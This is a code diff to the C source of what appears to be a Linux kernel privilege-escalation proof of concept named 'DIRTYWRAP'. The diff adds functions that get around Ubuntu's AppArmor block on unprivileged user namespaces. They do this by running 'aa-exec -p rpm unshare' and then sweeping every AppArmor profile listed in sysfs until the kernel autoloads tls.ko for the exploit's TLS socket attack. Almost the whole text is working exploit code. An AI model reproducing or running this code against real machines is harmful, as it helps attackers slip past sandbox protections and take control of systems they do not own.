@@ -9,8 +9,10 @@
 // authorized testing only. Not executed here.
 
 #define _GNU_SOURCE
+#include <ctype.h>
 #include <errno.h>
 #include <fcntl.h>
+#include <sys/stat.h>
 #include <netinet/in.h>
 #include <pthread.h>
 #include <sched.h>
@@ -131,6 +133,111 @@ static int first_wrong_byte(int target) {
     return -1;
 }
 
+// --- AppArmor-assisted tls.ko autoload ------------------------------------
+// Ubuntu blocks unprivileged user namespaces for most AppArmor profiles. The
+// original PoC used `aa-exec -p rpm unshare -Urn ip l a x type bond`: rpm is
+// permitted to create a userns, and bonding depends on tls, so the kernel
+// autoloads tls.ko. Here we try that, plain unshare, then every profile listed
+// in AppArmor's sysfs interface (DIRTYWRAP_AA_AUTO=0 disables the sweep;
+// DIRTYWRAP_AA_PROFILE=name1,name2 tries specific profiles first).
+static int tls_loaded(void) {
+    struct stat st;
+    if (stat("/sys/module/tls", &st) == 0) return 1;
+    FILE *f = fopen("/proc/modules", "r");
+    if (f) {
+        char line[512];
+        while (fgets(line, sizeof(line), f))
+            if (!strncmp(line, "tls ", 4)) { fclose(f); return 1; }
+        fclose(f);
+    }
+    return 0;
+}
+
+static void print_aa_profile(void) {
+    FILE *f = fopen("/proc/self/attr/current", "r");
+    if (!f) return;
+    char b[512];
+    if (fgets(b, sizeof(b), f)) {
+        b[strcspn(b, "\n")] = '\0';
+        fprintf(stderr, "[*] AppArmor profile: %s\n", b);
+    }
+    fclose(f);
+}
+
+static int safe_profile(const char *p) {
+    if (!p || !*p || strlen(p) > 128) return 0;
+    for (const char *c = p; *c; c++)
+        if (!isalnum((unsigned char)*c) && *c != '-' && *c != '_' && *c != '.' &&
+            *c != '/' && *c != '+' && *c != '@') return 0;
+    return 1;
+}
+
+static int try_autoload(const char *profile) {
+    const char *base = "unshare -Urn ip l a x type bond 2>/dev/null";
+    char cmd[1024];
+    if (profile) {
+        if (!safe_profile(profile)) return 0;
+        snprintf(cmd, sizeof(cmd), "aa-exec -p %s %s 2>/dev/null", profile, base);
+    } else {
+        snprintf(cmd, sizeof(cmd), "%s", base);
+    }
+    int rc = system(cmd);
+    (void)rc;
+    return tls_loaded();
+}
+
+static void try_profiles_csv(const char *csv) {
+    char buf[1024];
+    snprintf(buf, sizeof(buf), "%s", csv);
+    for (char *tok = strtok(buf, ","); tok; tok = strtok(NULL, ",")) {
+        if (try_autoload(tok)) {
+            fprintf(stderr, "[+] tls.ko autoloaded via aa-exec -p %s\n", tok);
+            return;
+        }
+    }
+}
+
+static void autoload_tls(void) {
+    if (tls_loaded()) return;
+    print_aa_profile();
+
+    const char *explicit = getenv("DIRTYWRAP_AA_PROFILE");
+    if (explicit) {
+        try_profiles_csv(explicit);
+        if (tls_loaded()) return;
+    }
+    if (try_autoload("rpm")) {
+        fprintf(stderr, "[+] tls.ko autoloaded via aa-exec -p rpm\n");
+        return;
+    }
+    if (try_autoload(NULL)) {
+        fprintf(stderr, "[+] tls.ko autoloaded via plain unshare\n");
+        return;
+    }
+    const char *auto_mode = getenv("DIRTYWRAP_AA_AUTO");
+    if (auto_mode && !strcmp(auto_mode, "0")) return;
+
+    FILE *f = fopen("/sys/kernel/security/apparmor/profiles", "r");
+    if (!f) {
+        fprintf(stderr, "[!] AppArmor profile list unreadable; cannot auto-probe\n");
+        return;
+    }
+    char line[512];
+    int tried = 0;
+    while (fgets(line, sizeof(line), f) && tried < 32) {
+        char name[256];
+        if (sscanf(line, "%255s", name) != 1 || !safe_profile(name)) continue;
+        tried++;
+        if (try_autoload(name)) {
+            fprintf(stderr, "[+] tls.ko autoloaded via aa-exec -p %s\n", name);
+            break;
+        }
+    }
+    fclose(f);
+    if (!tls_loaded())
+        fprintf(stderr, "[!] no AppArmor profile allowed userns creation; tls.ko still missing\n");
+}
+
 // --- ELF64 helpers: map e_entry (a vaddr) to its file offset ---------------
 static uint16_t rd16(const unsigned char *p) { return (uint16_t)(p[0] | (p[1] << 8)); }
 static uint32_t rd32(const unsigned char *p) {
@@ -191,10 +298,7 @@ int main(int argc, char **argv) {
     if (connect(sock_fd, (struct sockaddr *)&addr, alen) < 0) die("connect");
 
     // Make tls.ko available (autoload via bonding inside a userns).
-    if (system("aa-exec -p rpm unshare -Urn ip l a x type bond 2>/dev/null || "
-               "unshare -Urn ip l a x type bond 2>/dev/null") != 0) {
-        /* best-effort, just like the Python version */
-    }
+    autoload_tls(); // best-effort: AppArmor-assisted tls.ko autoload
 
     if (setsockopt(sock_fd, SOL_TCP, TCP_ULP, "tls", strlen("tls")) < 0) {
         if (errno == ENOENT)
